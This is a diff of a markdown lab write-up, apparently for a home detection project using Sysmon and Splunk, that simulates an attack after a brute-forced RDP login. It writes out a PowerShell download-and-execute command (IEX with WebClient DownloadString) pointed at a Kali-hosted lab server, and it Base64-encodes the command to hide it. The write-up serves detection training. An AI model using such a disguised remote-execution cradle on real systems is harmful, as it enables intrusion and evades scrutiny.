@@ -28,6 +28,9 @@ From initial brute force attack, used the RDP access to run a Base64-encoded Pow
 ```
 * **Confirm Sysmon is sending log data to Splunk**, (check [Project Setup](../setup.md), Add-ons/Splunk Universal Forwarder)
 * **Confirm a working RDP session** to the Windows VM using the account cracked in the brute force detection
+
+<br>
+
 * **Set up the "Malicious" Script**, which in this lab, will only collect harmless system information and serve it over a local server using this script in the Kali Linux Command Line:
 
 ```bash
@@ -52,7 +55,13 @@ python3 -m http.server 8080
 | `"Lab test: script ran" \| Out-File "$env:TEMP\lab-test.txt"` | Saves a `.txt` file in Window's temproary folders, and writes "`Lab test: script ran`". `Out-File` is a PowerShell command saves the string into the `.txt` file. `$env:TEMP\lab-test.txt` shortcut that creates the destination path (to the users' temp folder) |
 | `EOF` | Closes the `.txt` file which finishes writiing inside `updates.ps1` |
 | `python3 -m http.server 8080` | Launches a Python built-in server on TCP port 8080 to serve files over | 
-* This creates a web server running on the Kali Linux VM so that the Windows VM can download the file, which is realistic to how a real attacker would host a payload 
+* This creates a web server running on the Kali Linux VM so that the Windows VM can download the file, which is realistic to how a real attacker would host a payload
+
+### Results:
+![Creating 'Malicious' Script](../images/make-powershell-script.png)
+
+<br>
+
 * **Encode the command** that will be ran on the target machinie, to somewhat disguise the command from first glance like a real attacker:
 ```bash
 echo -n "IEX (New-Object Net.WebClient).DownloadString('http://192.168.20.12:8080/update.ps1')" | iconv -t UTF-16LE | base64 -w 0; echo
@@ -64,4 +73,5 @@ echo -n "IEX (New-Object Net.WebClient).DownloadString('http://192.168.20.12:808
 | `iconv -t UTF-16LE` \| `base64 -w 0` | Encodes the command with UTF-16LE, then to Base64 (to turn into ASCII text). `-w 0` disables line wrapping to make the encoded text one unbroken string |
 
 <br><br>
+
 
